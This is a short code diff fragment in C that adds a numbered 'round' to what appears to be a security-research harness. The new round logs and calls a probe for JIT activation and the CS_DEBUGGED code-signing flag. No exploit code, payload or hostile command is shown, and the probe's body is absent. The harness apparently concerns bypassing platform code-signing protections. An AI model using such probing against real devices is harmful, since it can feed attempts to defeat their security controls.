+            rlog("*** rounds=522: JIT activation + CS_DEBUGGED probe ***\n\n");
+            fflush(stdout);
+            r522_jit_probe();
             goto done;
         }
         if (rounds == 521) {
